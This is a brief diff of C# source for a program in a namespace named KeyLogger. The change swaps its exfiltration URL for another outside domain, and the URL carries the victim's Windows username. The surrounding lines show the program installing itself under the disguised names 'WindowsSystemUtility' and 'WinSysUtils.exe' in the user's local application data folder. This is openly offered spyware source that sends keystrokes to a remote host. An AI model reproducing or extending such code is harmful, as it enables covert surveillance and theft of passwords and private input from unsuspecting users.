@@ -17,7 +17,7 @@ namespace KeyLogger
     {
         private static string buf = "";
         private static readonly HttpClient client = new HttpClient();
-        private static readonly string apiUrl = "https://keylogger.delphigamerz.xyz/log?username=" + Environment.UserName;
+        private static readonly string apiUrl = "https://keylogger.nullsect0r.tech/log?username=" + Environment.UserName;
 
         private static string InstallDir = Path.Combine(Environment.GetFolderPath(Environment.SpecialFolder.LocalApplicationData), "WindowsSystemUtility");
         private static string InstallPath = Path.Combine(InstallDir, "WinSysUtils.exe");
